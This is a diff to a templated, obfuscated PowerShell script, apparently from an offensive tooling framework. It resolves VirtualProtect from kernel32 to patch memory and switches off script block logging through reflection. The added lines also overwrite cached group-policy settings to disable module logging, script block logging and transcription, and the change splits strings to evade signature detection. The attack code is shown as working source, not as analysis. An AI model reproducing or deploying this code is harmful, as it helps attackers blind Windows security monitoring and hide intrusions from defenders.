@@ -54,7 +54,7 @@ function >><FUNCTION2>>< {
 >><VAR8>>< = 0
 #jump
 >><VAR9>><=[System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer(
-    (>><FUNCTION1>>< $(""+<><kernel32.dll<><+"") VirtualProtect), 
+    (>><FUNCTION1>>< $(""+<><kernel32.dll<><+"") $(""+<><VirtualProtect<><+"")),
     (>><FUNCTION2>>< @([IntPtr], [UInt32], [UInt32], [UInt32].MakeByRefType()) ([Bool]))
 )
 #jump
@@ -77,6 +77,18 @@ if (-not >><VAR19>><) { >><VAR19>>< = >><VAR17>><.GetField(""+<><enableScriptBlo
 if (>><VAR19>><) { >><VAR19>><.SetValue($null, 0); '__sbl' }
 >><VAR20>>< = >><VAR17>><.GetField(""+<><scriptBlockLoggingExplicitlyDisabled<><+"", >><VAR18>><)
 if (>><VAR20>><) { >><VAR20>><.SetValue($null, $true) }
+>><VAR21>>< = [System.Management.Automation.PowerShell].Assembly.GetType(""+<><System.Management.Automation.Utils<><+"")
+if (>><VAR21>><) {
+    >><VAR22>>< = >><VAR21>><.GetField(""+<><cachedGroupPolicySettings<><+"", >><VAR18>><)
+    if (>><VAR22>><) {
+        >><VAR23>>< = >><VAR22>><.GetValue($null)
+        if (>><VAR23>><) {
+            >><VAR23>><[""+<><HKEY_LOCAL_MACHINE\SOFTWARE\Policies\Microsoft\Windows\PowerShell\ModuleLogging<><+""] = 0
+            >><VAR23>><[""+<><HKEY_LOCAL_MACHINE\SOFTWARE\Policies\Microsoft\Windows\PowerShell\ScriptBlockLogging<><+""] = 0
+            >><VAR23>><[""+<><HKEY_LOCAL_MACHINE\SOFTWARE\Policies\Microsoft\Windows\PowerShell\Transcription<><+""] = 0
+        }
+    }
+}
 #jump
 Remove-Item Function:>><FUNCTION2>><
 #jump
